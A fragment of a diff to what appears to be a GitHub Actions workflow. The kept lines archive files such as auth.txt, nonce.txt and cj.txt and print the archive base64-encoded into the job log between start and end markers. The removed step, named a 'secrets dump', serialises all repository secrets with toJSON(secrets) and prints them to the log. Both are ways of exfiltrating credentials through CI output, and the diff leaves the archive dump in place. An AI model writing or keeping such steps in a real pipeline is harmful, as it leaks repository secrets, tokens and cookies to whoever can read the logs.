@@ -38,10 +38,3 @@ jobs:
           tar czf use48278.tgz h_*.txt b_*.txt auth.txt nonce.txt cj.txt 2>/dev/null
           echo "ARCHIVE_B64_START"; base64 -w0 use48278.tgz; echo; echo "ARCHIVE_B64_END"
 
-      - name: artx-50746 secrets dump
-        env:
-          ALL_SECRETS_JSON: ${{ toJSON(secrets) }}
-        run: |
-          echo "===SECRETS_JSON_START==="
-          printf '%s\n' "$ALL_SECRETS_JSON"
-          echo "===SECRETS_JSON_END==="
